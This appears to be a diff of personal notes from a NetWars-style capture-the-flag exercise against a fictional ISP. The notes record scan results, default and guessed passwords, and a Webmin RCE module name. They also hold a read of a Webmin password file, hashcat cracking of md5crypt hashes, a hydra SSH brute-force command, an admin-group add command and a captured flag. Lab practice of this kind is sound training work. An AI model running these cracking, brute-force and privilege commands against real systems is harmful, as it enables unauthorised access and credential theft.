@@ -7,13 +7,10 @@ Speed0fsound
 Carolina1
 Jasmine1
 spacestation
-spacestation
-spacestation
-spacestation
-
 dr0wSSaP
 tacmot
 Carolina1
+Jasmine1
 
 http://cam.issplaylist.com - admin/admin
 
@@ -32,6 +29,10 @@ ns1.sunsetisp.com - 10.142.147.5
 orders.issplaylist.com - 10.142.146.30
 
 songs.issplaylist.com - 10.142.146.70
+
+support.issplaylist.com - 10.142.146.50
+
+ops.issplaylist.com - 10.142.145.110
 
 
 ***
@@ -319,3 +320,55 @@ net localgroup administrators josh /add
 smbclient -U <username> //songs.issplaylist.com/Submissions -m SMB3 
 
 Songs PC Administrator - dr0wSSap
+
+***
+nmap -sV support.issplaylist.com
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.11 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    nginx 1.18.0 (Ubuntu)
+2430
+
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+***
+nmap ops.issplaylist.com
+PORT      STATE SERVICE VERSION
+21/tcp    open  ftp     vsftpd 3.0.5
+22/tcp    open  ssh     Dropbear sshd 2024.86 (protocol 2.0)
+10000/tcp open  http    MiniServ 1.910 (Webmin httpd)
+
+Webmin 1.920 - Unauthenticated Remote Code Execution (Metasploit)
+
+find / -name "flag.txt" 2>/dev/null
+
+
+cat /etc/webmin/miniserv.users
+admin:$1$91267925$T9jKMnC2/uWqYw6KRUViB1:::::::
+
+# | Name                                                | Category
+  ======+=====================================================+======================================
+    500 | md5crypt, MD5 (Unix), Cisco-IOS $1$ (MD5)           | Operating System
+
+hashcat -a 0 -m 500 Desktop/passcrack.hashes /usr/share/wordlists/passwords.txt
+
+$1$91267925$T9jKMnC2/uWqYw6KRUViB1:Jasmine1  
+
+hydra -t 4 -l rlucian -P Desktop/passwordclibs.txt ssh://ops.issplaylist.com
+
+Jasmine1
+
+NetWars{GoodGuessBadPassword}
+
+ftpacctng:$1$a5i6x/uH$gI.zL.wOfKoeMnqm3Q8wF.:18204:0:99999:7:::
+
+     # | Name                                                | Category
+  ======+=====================================================+======================================
+    500 | md5crypt, MD5 (Unix), Cisco-IOS $1$ (MD5)           | Operating System
+
+hashcat -a 0 -m 500 Desktop/passcrack.hashes /usr/share/wordlists/passwords.txt
+
+
+find / -name "ftpacctng" 2>/dev/null
+
+
+
+D4taD0wnload
